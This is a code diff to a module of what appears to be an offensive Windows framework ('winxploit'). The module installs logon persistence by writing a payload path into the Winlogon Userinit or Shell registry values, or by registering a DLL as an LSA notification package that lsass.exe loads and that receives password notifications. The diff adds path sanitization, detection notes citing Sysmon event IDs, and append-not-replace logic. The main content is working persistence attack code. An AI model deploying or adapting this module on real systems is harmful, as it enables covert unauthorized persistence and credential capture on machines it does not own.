@@ -24,9 +24,16 @@ Winlogon executes:
 OPSEC considerations:
     - **MEDIUM**: Winlogon keys are monitored by some EDR products and are
       checked by forensic tools like Autoruns.  Modifying ``Userinit`` or
-      ``Shell`` is relatively well-known.  Notification packages are less
-      commonly inspected.
+      ``Shell`` is a well-known persistence vector.  Notification packages
+      are less commonly inspected but more dangerous (LSASS context).
     - Registry modifications generate Sysmon Event ID 13.
+
+Detection surface:
+    - Sysmon Event ID 13 (registry value set for Winlogon keys)
+    - Sysmon Event ID 1 (process creation of injected binary at logon)
+    - Sysmon Event ID 7 (image load for notification package DLL)
+    - Autoruns / SysInternals inspection
+    - Well-known persistence vector (MEDIUM OPSEC)
 
 Prerequisites:
     - Local Administrator access (all methods require HKLM writes).
@@ -58,6 +65,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -74,15 +82,19 @@ class WinlogonPersistence(BaseModule):
     every user logon.  Three methods are supported:
 
     - **userinit**: Appends a binary path to the ``Userinit`` value.
-    - **shell**: Replaces or appends to the ``Shell`` value.
+      The original ``userinit.exe`` is preserved (comma-separated).
+    - **shell**: Appends to (not replaces) the ``Shell`` value to avoid
+      breaking the user desktop.  Explorer.exe remains the primary shell.
     - **notification_package**: Adds a DLL to the LSA Notification Packages.
+      The DLL is loaded by ``lsass.exe`` and receives password notifications.
 
     Workflow:
         1. Verify Administrator privileges.
-        2. Back up the current registry value.
-        3. Modify the value to include the payload.
-        4. Verify the modification.
-        5. Record artifacts for cleanup.
+        2. Sanitize DLL/binary path inputs.
+        3. Back up the current registry value.
+        4. Modify the value to include the payload (appending, not replacing).
+        5. Verify the modification.
+        6. Record artifacts for cleanup.
     """
 
     # -- Module metadata ----------------------------------------------------
@@ -104,9 +116,10 @@ class WinlogonPersistence(BaseModule):
     required_access = RequiredAccess.LOCAL_SHELL
     opsec_rating = OpsecRating.MEDIUM
     opsec_artifacts = [
-        "Registry modification (Sysmon Event ID 13)",
+        "Registry value modification (Sysmon Event ID 13)",
         "Modified Userinit/Shell/Notification Package visible in Autoruns",
         "Process creation at logon (Sysmon Event ID 1)",
+        "DLL image load by lsass.exe for notification packages (Sysmon Event ID 7)",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = True
@@ -198,6 +211,16 @@ class WinlogonPersistence(BaseModule):
                     details=f"{method} method requires BINARY_PATH"
                 )
 
+            # Sanitize path input in check phase
+            try:
+                path_to_check = dll_path if method == "notification_package" else binary_path
+                if path_to_check:
+                    sanitize_command_arg(path_to_check)
+            except ValueError as exc:
+                return CheckResult.not_vulnerable(
+                    details=f"Invalid path input: {exc}"
+                )
+
             # Check registry key accessibility
             reg_key = _LSA_KEY if method == "notification_package" else _WINLOGON_KEY
             stdout, _, rc = await self._exec(
@@ -225,10 +248,11 @@ class WinlogonPersistence(BaseModule):
         """Install Winlogon persistence.
 
         Steps:
-            1. Back up the current registry value.
-            2. Modify the value to include the payload.
-            3. Verify the modification.
-            4. Record artifacts.
+            1. Sanitize DLL/binary path inputs.
+            2. Back up the current registry value.
+            3. Modify the value to include the payload.
+            4. Verify the modification.
+            5. Record artifacts.
         """
         start_time = datetime.now(UTC)
         output_lines: list[str] = []
@@ -247,6 +271,17 @@ class WinlogonPersistence(BaseModule):
         method = str(self.get_option("METHOD")).lower()
         dll_path = self.get_option("DLL_PATH") or ""
         binary_path = self.get_option("BINARY_PATH") or ""
+
+        # Sanitize DLL/binary path inputs
+        try:
+            if dll_path:
+                dll_path = sanitize_command_arg(dll_path)
+            if binary_path:
+                binary_path = sanitize_command_arg(binary_path)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
 
         self._method = method
 
@@ -296,6 +331,15 @@ class WinlogonPersistence(BaseModule):
                 output="\n".join(output_lines),
             )
 
+        output_lines.append("")
+        output_lines.append("[*] Detection surface:")
+        output_lines.append("    - Sysmon Event ID 13 (registry value set)")
+        output_lines.append("    - Sysmon Event ID 1 (process creation at logon)")
+        if method == "notification_package":
+            output_lines.append(
+                "    - Sysmon Event ID 7 (DLL loaded by lsass.exe)"
+            )
+        output_lines.append("    - Well-known persistence (MEDIUM OPSEC)")
         output_lines.append("")
         output_lines.append("=" * 70)
         output_lines.append("  PERSISTENCE INSTALLED")
@@ -373,7 +417,11 @@ class WinlogonPersistence(BaseModule):
         output_lines: list[str],
         artifacts: list[Artifact],
     ) -> ModuleResult | None:
-        """Append a binary to the Userinit registry value."""
+        """Append a binary to the Userinit registry value.
+
+        Preserves the original ``userinit.exe`` entry by appending the
+        payload path after a comma.  The Userinit value is comma-separated.
+        """
         self._reg_key = _WINLOGON_KEY
         self._reg_value_name = "Userinit"
 
@@ -387,13 +435,15 @@ class WinlogonPersistence(BaseModule):
         self._original_value = current
         output_lines.append(f"[*] Current value: {current}")
 
-        # Append payload (Userinit values are comma-separated)
+        # Check if payload is already appended
         if binary_path.lower() in current.lower():
             output_lines.append(
                 "[!] Binary already in Userinit value -- no modification needed"
             )
             return None
 
+        # Append payload (Userinit values are comma-separated)
+        # Ensure the original value ends with a comma before appending
         new_value = f"{current.rstrip(',')},{binary_path},"
         output_lines.append(f"[*] New value: {new_value}")
         output_lines.append("")
@@ -412,7 +462,7 @@ class WinlogonPersistence(BaseModule):
             )
 
         self._modification_made = True
-        output_lines.append("[+] Userinit value modified")
+        output_lines.append("[+] Userinit value modified (appended, not replaced)")
 
         artifacts.append(
             Artifact(
@@ -453,7 +503,11 @@ class WinlogonPersistence(BaseModule):
         output_lines: list[str],
         artifacts: list[Artifact],
     ) -> ModuleResult | None:
-        """Modify the Shell registry value."""
+        """Append to the Shell registry value (not replace).
+
+        Preserves ``explorer.exe`` as the primary shell to avoid breaking
+        the user desktop.  The payload is appended after a comma.
+        """
         self._reg_key = _WINLOGON_KEY
         self._reg_value_name = "Shell"
 
@@ -467,15 +521,19 @@ class WinlogonPersistence(BaseModule):
         self._original_value = current
         output_lines.append(f"[*] Current value: {current}")
 
-        # Append payload (comma-separated)
+        # Check if payload is already appended
         if binary_path.lower() in current.lower():
             output_lines.append(
                 "[!] Binary already in Shell value -- no modification needed"
             )
             return None
 
+        # Append payload (comma-separated) -- preserve explorer.exe
         new_value = f"{current},{binary_path}"
         output_lines.append(f"[*] New value: {new_value}")
+        output_lines.append(
+            "[*] Note: explorer.exe preserved as primary shell"
+        )
         output_lines.append("")
 
         output_lines.append("[*] Writing modified Shell value ...")
@@ -492,7 +550,7 @@ class WinlogonPersistence(BaseModule):
             )
 
         self._modification_made = True
-        output_lines.append("[+] Shell value modified")
+        output_lines.append("[+] Shell value modified (appended, not replaced)")
 
         artifacts.append(
             Artifact(
